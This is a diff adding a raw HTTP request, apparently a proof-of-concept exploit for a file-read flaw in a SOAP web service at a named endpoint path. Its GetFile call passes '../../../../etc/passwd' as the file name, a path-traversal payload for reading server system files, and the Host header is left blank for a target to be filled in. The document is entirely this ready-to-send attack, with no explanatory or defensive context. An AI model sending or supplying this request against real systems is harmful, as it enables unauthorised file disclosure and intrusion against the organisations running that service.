@@ -1,0 +1,16 @@
+POST /cwbase/service/cepp/PurBidSupplementSrv.asmx HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 296
+Content-Type: application/soap+xml; charset=utf-8
+User-Agent: Mozilla/5.0 (Mac OS X 13_2) AppleWebKit/537.36 (KHTML, like Gecko) Edge/109.0 Safari/537.36
+
+<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="http://webservice.example.com/">
+  <soapenv:Header/>
+  <soapenv:Body>
+    <web:GetFile>
+      <web:FileName>../../../../etc/passwd</web:FileName>
+    </web:GetFile>
+  </soapenv:Body>
+</soapenv:Envelope>
